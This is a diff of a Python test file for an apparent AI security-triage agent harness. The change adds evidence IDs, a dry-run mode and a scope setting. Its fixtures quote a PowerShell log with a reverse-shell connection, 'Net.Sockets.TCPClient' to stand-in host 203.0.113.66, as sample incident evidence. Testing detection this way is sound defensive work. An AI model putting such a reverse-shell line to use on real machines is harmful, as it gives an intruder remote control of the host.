@@ -17,8 +17,8 @@ REVSHELL = ("2026-11-28T15:20:11Z wks07 PowerShell EventID=4104 ScriptBlock=\"$c
 CONNECT = "DestinationIp=203.0.113.66 DestinationPort=443 Initiated=true"
 REPORT = """Summary: powershell.exe on wks07 held a reverse shell to 203.0.113.66 for hours, bypassing the proxy.
 Evidence:
-- "Net.Sockets.TCPClient('203.0.113.66',443)"
-- "DestinationIp=203.0.113.66 DestinationPort=443 Initiated=true"
+- [E1] "Net.Sockets.TCPClient('203.0.113.66',443)" - the script opens a raw TCP shell
+- [E1] "DestinationIp=203.0.113.66 DestinationPort=443 Initiated=true" - powershell.exe connected out
 Verdict: malicious
 Next steps:
 - [change] block 203.0.113.66 for wks07"""
@@ -33,8 +33,10 @@ def tools(*calls):
 
 
 def handoff(to, cite, *quotes, i=0):
+    """Quotes are text from E1, or (id, text) pairs."""
+    items = [q if isinstance(q, tuple) else ("E1", q) for q in quotes]
     return tools(call("handoff", i, summary=f"moving to {to}", next_skill=to, cite=cite,
-                      evidence=[{"quote": q, "note": "seen"} for q in quotes]))
+                      evidence=[{"id": rid, "quote": q, "note": "seen"} for rid, q in items]))
 
 
 class OperatorCase(unittest.TestCase):
@@ -54,11 +56,12 @@ class OperatorCase(unittest.TestCase):
         d.mkdir(parents=True)
         (d / "SKILL.md").write_text(text, encoding="utf-8")
 
-    def runner(self, script, temperament="low", quiver=None, start="", reason="", approve=deny_all, **kw):
+    def runner(self, script, temperament="low", quiver=None, start="", reason="", approve=deny_all, shadow=False,
+               **kw):
         op = config.load(self.root)
         self.assertEqual(op.problems(), [])
         t = op.levels[temperament]
-        reg = Registry(op.tools, op.root, t, approve=approve)
+        reg = Registry(op.tools, op.root, t, approve=approve, dry_run=shadow, scope=op.scope)
         q = build_quiver(op.skills, t, op.levels, reg.base(), reg.risks(), quiver, start)
         self.model = ScriptedModel(script)
         self.audit = Audit(self.state / "audit.jsonl")
